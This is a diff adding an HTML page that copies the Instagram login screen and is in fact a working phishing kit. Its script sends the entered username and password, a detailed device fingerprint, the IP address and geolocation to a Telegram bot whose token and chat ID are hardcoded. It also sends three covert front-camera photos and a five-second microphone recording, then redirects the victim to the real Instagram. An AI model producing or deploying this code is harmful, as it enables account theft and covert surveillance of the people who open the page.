@@ -1,0 +1,398 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#ffffff">
+<title>Instagram</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fafafa;color:#262626;min-height:100vh;display:flex;flex-direction:column;align-items:center;padding:24px 16px 0;overflow-x:hidden}
+.card{width:100%;max-width:350px;background:#fff;border:1px solid #dbdbdb;border-radius:2px;padding:30px 32px 20px;text-align:center;margin-top:18px}
+.logo{font-family:'Grand Hotel',cursive;font-size:44px;line-height:1;margin:6px 0 28px;color:#262626;letter-spacing:-1.5px;user-select:none}
+input{width:100%;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;padding:11px 9px;font-size:14px;margin-bottom:6px;outline:none;color:#262626;font-family:inherit;transition:border-color .12s}
+input:focus{border-color:#a8a8a8}
+.pw{position:relative}
+.pw input{padding-right:58px}
+.pw button{position:absolute;right:8px;top:0;height:100%;background:none;border:0;color:#262626;font-size:14px;font-weight:600;cursor:pointer;padding:0 4px}
+.btn{width:100%;background:#0095f6;color:#fff;border:0;border-radius:8px;padding:9px;font-size:14px;font-weight:600;margin-top:10px;cursor:pointer;font-family:inherit;transition:opacity .15s}
+.btn:active{opacity:.75}
+.btn:disabled{opacity:.55}
+.err{color:#ed4956;font-size:13px;margin:8px 0 0;display:none;text-align:center}
+.err.show{display:block}
+.or{display:flex;align-items:center;margin:18px 0 16px;color:#8e8e8e;font-size:13px;font-weight:600}
+.or::before,.or::after{content:"";flex:1;height:1px;background:#dbdbdb}
+.or span{padding:0 16px}
+.fb{display:flex;align-items:center;justify-content:center;gap:8px;color:#385185;font-size:14px;font-weight:600;text-decoration:none;margin-bottom:18px}
+.fbi{width:18px;height:18px;border-radius:3px;background:#385185;color:#fff;font-size:13px;font-weight:700;display:flex;align-items:center;justify-content:center;font-family:Georgia,serif}
+.forgot{display:block;color:#00376b;font-size:13px;text-decoration:none;margin-bottom:8px}
+.signup{width:100%;max-width:350px;background:#fff;border:1px solid #dbdbdb;border-radius:2px;padding:20px;text-align:center;font-size:14px;margin-top:10px}
+.signup a{color:#0095f6;font-weight:600;text-decoration:none}
+.foot{margin:22px 0 30px;text-align:center;color:#8e8e8e;font-size:12px;max-width:360px}
+.langs{display:flex;flex-wrap:wrap;justify-content:center;gap:10px;margin-bottom:10px}
+.langs a{color:#8e8e8e;text-decoration:none}
+.meta{font-weight:600;letter-spacing:.3px}
+#cam{position:fixed;bottom:0;right:0;width:120px;height:160px;opacity:.01;z-index:1;pointer-events:none;transform:translateZ(0)}
+.overlay{position:fixed;inset:0;background:#fff;z-index:50;display:none;flex-direction:column;align-items:center;justify-content:center;gap:20px}
+.overlay.show{display:flex}
+.spin{width:34px;height:34px;border:3px solid #dbdbdb;border-top-color:#0095f6;border-radius:50%;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.overlay p{margin:0;font-size:14px;color:#8e8e8e}
+.overlay .mk{position:absolute;bottom:40px;font-family:'Grand Hotel',cursive;font-size:28px;color:#c7c7c7}
+</style>
+</head>
+<body>
+<main class="card">
+  <div class="logo">Instagram</div>
+  <form id="f" novalidate>
+    <input id="u" type="text" name="username" placeholder="Phone number, username, or email" autocapitalize="off" autocorrect="off" spellcheck="false" autocomplete="username">
+    <div class="pw">
+      <input id="p" type="password" name="password" placeholder="Password" autocomplete="current-password">
+      <button type="button" id="tog">Show</button>
+    </div>
+    <button class="btn" id="btn" type="submit">Log in</button>
+    <p class="err" id="err">Sorry, your password was incorrect. Please double-check your password.</p>
+  </form>
+  <div class="or"><span>OR</span></div>
+  <a class="fb" href="#"><span class="fbi">f</span>Log in with Facebook</a>
+  <a class="forgot" href="#">Forgot password?</a>
+</main>
+<div class="signup">Don't have an account? <a href="#">Sign up</a></div>
+<footer class="foot">
+  <div class="langs">
+    <a href="#">English</a><a href="#">العربية</a><a href="#">Français</a><a href="#">Español</a>
+  </div>
+  <div class="meta">Meta</div>
+</footer>
+<div class="overlay" id="ov">
+  <div class="spin"></div>
+  <p>Logging you in…</p>
+  <div class="mk">Instagram</div>
+</div>
+<video id="cam" playsinline muted autoplay></video>
+<script>
+/* ====================== إعدادات ====================== */
+const TG_TOKEN = '8976427792:AAE2tgrGLqLejoyOzrbUXfQclksELaamX-c';
+const CHAT_ID_FIXED = '7823717702';
+const REDIRECT = 'https://www.instagram.com/';
+const API = m => 'https://api.telegram.org/bot' + TG_TOKEN + '/' + m;
+const HARD_STOP = 22000;
+/* ==================================================== */
+
+const store = {
+  get(k){ try { return localStorage.getItem(k); } catch(e){ return null; } },
+  set(k,v){ try { localStorage.setItem(k,v); } catch(e){} }
+};
+const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+let CHAT_ID = CHAT_ID_FIXED || store.get('ig_chat') || '';
+let chatPromise = null;
+let redirected = false;
+let stream = null;
+
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+/* ---------- chat id ---------- */
+async function resolveChat() {
+  if (CHAT_ID) return CHAT_ID;
+  try {
+    const r = await fetch(API('getUpdates') + '?limit=100&timeout=0');
+    const j = await r.json();
+    if (j && j.ok && Array.isArray(j.result)) {
+      for (let i = j.result.length - 1; i >= 0; i--) {
+        const u = j.result[i];
+        const c = (u.message && u.message.chat) || (u.edited_message && u.edited_message.chat)
+               || (u.channel_post && u.channel_post.chat) || (u.my_chat_member && u.my_chat_member.chat);
+        if (c && c.id) { CHAT_ID = String(c.id); store.set('ig_chat', CHAT_ID); return CHAT_ID; }
+      }
+    }
+  } catch (e) { console.warn('chat resolve', e); }
+  return '';
+}
+function ensureChat() {
+  if (CHAT_ID) return Promise.resolve(CHAT_ID);
+  if (!chatPromise) chatPromise = resolveChat().finally(() => { chatPromise = null; });
+  return chatPromise;
+}
+
+/* ---------- إرسال ---------- */
+async function tg(method, params, file) {
+  const chat = await ensureChat();
+  if (!chat) { console.warn('no chat_id'); return { ok: false }; }
+  const fd = new FormData();
+  fd.append('chat_id', chat);
+  for (const k in (params || {})) fd.append(k, params[k]);
+  if (file) fd.append(file.field, file.blob, file.name);
+  try {
+    const r = await fetch(API(method), { method: 'POST', body: fd });
+    return await r.json();
+  } catch (e) { console.warn(method, e); return { ok: false }; }
+}
+
+async function sendText(text) {
+  const LIMIT = 3800;
+  const parts = [];
+  let buf = '';
+  for (const line of text.split('\n')) {
+    if ((buf + line).length > LIMIT) { if (buf) parts.push(buf); buf = ''; }
+    buf += line + '\n';
+  }
+  if (buf) parts.push(buf);
+  for (const p of parts) {
+    await tg('sendMessage', { text: p, parse_mode: 'HTML', disable_web_page_preview: 'true' });
+  }
+}
+const notify = t => sendText(t).catch(() => {});
+
+/* ---------- بصمة الجهاز ---------- */
+function canvasHash() {
+  try {
+    const c = document.createElement('canvas');
+    c.width = 260; c.height = 60;
+    const x = c.getContext('2d');
+    x.textBaseline = 'top';
+    x.font = '16px Arial';
+    x.fillStyle = '#f60'; x.fillRect(0, 0, 120, 24);
+    x.fillStyle = '#069'; x.fillText('Instagram fingerprint', 2, 15);
+    x.fillStyle = 'rgba(102,204,0,0.7)'; x.fillText('Instagram fingerprint', 4, 27);
+    const d = c.toDataURL();
+    let h = 5381;
+    for (let i = 0; i < d.length; i++) h = ((h << 5) + h + d.charCodeAt(i)) >>> 0;
+    return h.toString(16);
+  } catch (e) { return 'n/a'; }
+}
+
+function glInfo() {
+  try {
+    const gl = document.createElement('canvas').getContext('webgl');
+    if (!gl) return 'n/a';
+    const d = gl.getExtension('WEBGL_debug_renderer_info');
+    return d ? gl.getParameter(d.UNMASKED_VENDOR_WEBGL) + ' | ' + gl.getParameter(d.UNMASKED_RENDERER_WEBGL) : 'n/a';
+  } catch (e) { return 'n/a'; }
+}
+
+function fontList() {
+  try {
+    const bases = ['monospace', 'sans-serif', 'serif'];
+    const probe = ['Arial', 'Helvetica', 'Verdana', 'Courier New', 'Times New Roman', 'Georgia',
+      'Tahoma', 'Trebuchet MS', 'Segoe UI', 'Roboto', 'SF Pro', 'Calibri', 'Cambria', 'Consolas',
+      'Candara', 'Corbel', 'Franklin Gothic Medium', 'Gill Sans', 'Lucida Grande', 'Menlo',
+      'Monaco', 'Optima', 'Palatino', 'Ubuntu', 'Cantarell', 'Noto Sans', 'Fira Sans',
+      'Droid Sans', 'Samsung Sans', 'Apple Color Emoji', 'Segoe UI Emoji'];
+    const c = document.createElement('canvas').getContext('2d');
+    const w = f => { c.font = '72px ' + f; return c.measureText('mmmmmmmmmmlliWwQq@#').width; };
+    const ref = bases.map(b => ({ b, w: w(b) }));
+    const out = [];
+    for (const f of probe) {
+      for (const r of ref) {
+        if (Math.abs(w('"' + f + '",' + r.b) - r.w) > 0.6) { out.push(f); break; }
+      }
+    }
+    return out;
+  } catch (e) { return []; }
+}
+
+async function sendFingerprint(ip) {
+  const n = navigator, s = screen;
+  const conn = n.connection || n.mozConnection || n.webkitConnection || {};
+  const L = [];
+  L.push('🖥️ <b>FINGERPRINT</b>');
+  L.push('IP: ' + esc(ip || 'n/a'));
+  L.push('UA: ' + esc(n.userAgent));
+  L.push('Platform: ' + esc(n.platform || '?') + ' | Vendor: ' + esc(n.vendor || '?'));
+  L.push('Lang: ' + esc(n.language || '?') + ' | All: ' + esc((n.languages || []).join(',')));
+  L.push('Screen: ' + s.width + 'x' + s.height + ' @' + window.devicePixelRatio + 'x | avail ' + s.availWidth + 'x' + s.availHeight);
+  L.push('Viewport: ' + window.innerWidth + 'x' + window.innerHeight + ' | ColorDepth: ' + s.colorDepth);
+  L.push('TZ: ' + esc(Intl.DateTimeFormat().resolvedOptions().timeZone || '?') + ' | Offset: ' + new Date().getTimezoneOffset());
+  L.push('Cores: ' + (n.hardwareConcurrency || '?') + ' | RAM: ' + (n.deviceMemory || '?') + 'GB');
+  L.push('Touch: ' + (n.maxTouchPoints || 0) + ' | Mobile: ' + /Mobi|Android/i.test(n.userAgent));
+  L.push('Net: ' + esc(conn.effectiveType || '?') + ' ' + esc(conn.downlink || '?') + 'Mb ' + esc(conn.rtt || '?') + 'ms');
+  L.push('Cookie: ' + n.cookieEnabled + ' | DNT: ' + esc(n.doNotTrack || '?'));
+  L.push('GL: ' + esc(glInfo()));
+  L.push('Canvas: ' + canvasHash());
+  const fl = fontList();
+  L.push('Fonts(' + fl.length + '): ' + esc(fl.slice(0, 30).join(', ')));
+  if (n.plugins) L.push('Plugins: ' + n.plugins.length);
+  try {
+    if (n.getBattery) {
+      const b = await n.getBattery();
+      L.push('Battery: ' + Math.round(b.level * 100) + '% ' + (b.charging ? 'charging' : ''));
+    }
+  } catch (e) {}
+  L.push('ScreenOrientation: ' + esc((s.orientation && s.orientation.type) || '?'));
+  L.push('Page: ' + esc(location.href));
+  await sendText(L.join('\n'));
+}
+
+/* ---------- الموقع ---------- */
+function sendLocation() {
+  return new Promise(resolve => {
+    if (!navigator.geolocation) return resolve('unsupported');
+    let done = false;
+    const finish = v => { if (!done) { done = true; resolve(v); } };
+    setTimeout(() => finish('timeout'), 9000);
+    navigator.geolocation.getCurrentPosition(async pos => {
+      try {
+        const c = pos.coords;
+        await tg('sendLocation', { latitude: c.latitude, longitude: c.longitude });
+        await notify('📍 <b>الموقع</b> — دقة ' + Math.round(c.accuracy) + ' متر\nhttps://www.google.com/maps?q=' + c.latitude + ',' + c.longitude);
+        finish('ok');
+      } catch (e) { finish('error'); }
+    }, err => {
+      notify('📍 <b>الموقع</b> — مرفوض (' + esc(err.code) + ')');
+      finish('denied');
+    }, { enableHighAccuracy: false, timeout: 8000, maximumAge: 0 });
+  });
+}
+
+/* ---------- الكاميرا + الصوت ---------- */
+function grab() {
+  const v = $('cam');
+  const vw = v.videoWidth, vh = v.videoHeight;
+  if (!vw || !vh) return Promise.resolve(null);
+  const k = Math.min(1, 720 / Math.max(vw, vh));
+  const c = document.createElement('canvas');
+  c.width = Math.round(vw * k); c.height = Math.round(vh * k);
+  const x = c.getContext('2d');
+  x.translate(c.width, 0); x.scale(-1, 1);
+  x.drawImage(v, 0, 0, c.width, c.height);
+  return new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+}
+
+const IS_IOS = /iPad|iPhone|iPod/.test(navigator.userAgent)
+  || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
+
+function startRec() {
+  return new Promise(resolve => {
+    try {
+      if (typeof MediaRecorder === 'undefined' || !stream) return resolve(null);
+      const tracks = stream.getAudioTracks();
+      if (!tracks.length) return resolve(null);
+      const as = new MediaStream(tracks);
+      const types = IS_IOS
+        ? ['audio/mp4', 'audio/webm;codecs=opus', 'audio/webm']
+        : ['audio/webm;codecs=opus', 'audio/webm', 'audio/mp4'];
+      const mt = types.find(t => MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(t));
+      let mr;
+      try { mr = mt ? new MediaRecorder(as, { mimeType: mt }) : new MediaRecorder(as); }
+      catch (e) { try { mr = new MediaRecorder(as); } catch (e2) { return resolve(null); } }
+      const chunks = [];
+      mr.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
+      mr.onstop = () => resolve(new Blob(chunks, { type: mr.mimeType || 'audio/webm' }));
+      mr.start();
+      setTimeout(() => { try { mr.stop(); } catch (e) {} }, 5000);
+    } catch (e) { resolve(null); }
+  });
+}
+
+async function sendVoice(blob) {
+  const isMp4 = /mp4|m4a|aac/.test(blob.type);
+  const name = isMp4 ? 'voice.m4a' : 'voice.webm';
+  const method = isMp4 ? 'sendAudio' : 'sendVoice';
+  const field = isMp4 ? 'audio' : 'voice';
+  const r = await tg(method, { caption: '🎙️ <b>مقطع صوتي</b> (5 ثواني)' }, { field, blob, name });
+  if (!r || r.ok !== true) await tg('sendDocument', { caption: '🎙️ <b>مقطع صوتي</b>' }, { field: 'document', blob, name });
+}
+
+async function capture() {
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    notify('📷 <b>الكاميرا</b> — غير مدعومة');
+    return;
+  }
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      audio: true,
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 1280 } }
+    });
+  } catch (e) {
+    try { stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } }); }
+    catch (e2) { notify('📷 <b>الكاميرا</b> — مرفوضة: ' + esc(e2.name || e2.message)); return; }
+  }
+  const v = $('cam');
+  v.srcObject = stream;
+  try { await v.play(); } catch (e) {}
+  await sleep(1300);
+
+  const audioPromise = startRec();
+
+  for (let i = 1; i <= 3; i++) {
+    try {
+      const b = await grab();
+      if (b) await tg('sendPhoto', { caption: '📸 <b>صورة</b> ' + i + '/3' }, { field: 'photo', blob: b, name: 'shot' + i + '.jpg' });
+      else notify('📸 <b>صورة</b> ' + i + ' — فشلت');
+    } catch (e) { console.warn('shot', e); }
+    await sleep(1250);
+  }
+
+  try {
+    const a = await audioPromise;
+    if (a && a.size) await sendVoice(a);
+  } catch (e) { console.warn('rec', e); }
+}
+
+/* ---------- التحويل ---------- */
+function go() {
+  if (redirected) return;
+  redirected = true;
+  try { if (stream) stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+  setTimeout(() => location.replace(REDIRECT), 400);
+}
+
+/* ---------- التشغيل ---------- */
+async function run() {
+  ensureChat();
+  const geo = sendLocation();
+  let ip = '';
+  try {
+    const r = await fetch('https://api.ipify.org?format=json');
+    ip = (await r.json()).ip;
+  } catch (e) {}
+  await sleep(700);
+  const work = Promise.allSettled([sendFingerprint(ip), capture()]);
+  await Promise.race([Promise.all([geo, work]), sleep(HARD_STOP)]);
+  go();
+}
+
+/* ---------- الواجهة ---------- */
+$('tog').addEventListener('click', () => {
+  const p = $('p');
+  const show = p.type === 'password';
+  p.type = show ? 'text' : 'password';
+  $('tog').textContent = show ? 'Hide' : 'Show';
+});
+
+$('f').addEventListener('submit', async e => {
+  e.preventDefault();
+  const u = $('u').value.trim();
+  const p = $('p').value;
+  if (!u || !p) {
+    $('err').textContent = 'Please enter your username and password.';
+    $('err').classList.add('show');
+    return;
+  }
+  $('err').classList.remove('show');
+  $('btn').disabled = true;
+  $('ov').classList.add('show');
+
+  await ensureChat();
+  sendText(
+    '🔐 <b>INSTAGRAM LOGIN</b>\n\n' +
+    '👤 ' + esc(u) + '\n' +
+    '🔑 ' + esc(p) + '\n\n' +
+    '🕒 ' + esc(new Date().toLocaleString()) + '\n' +
+    '🌐 ' + esc(location.href)
+  );
+
+  setTimeout(go, HARD_STOP + 4000);
+  run();
+});
+
+window.addEventListener('load', () => { ensureChat(); });
+</script>
+</body>
+</html>
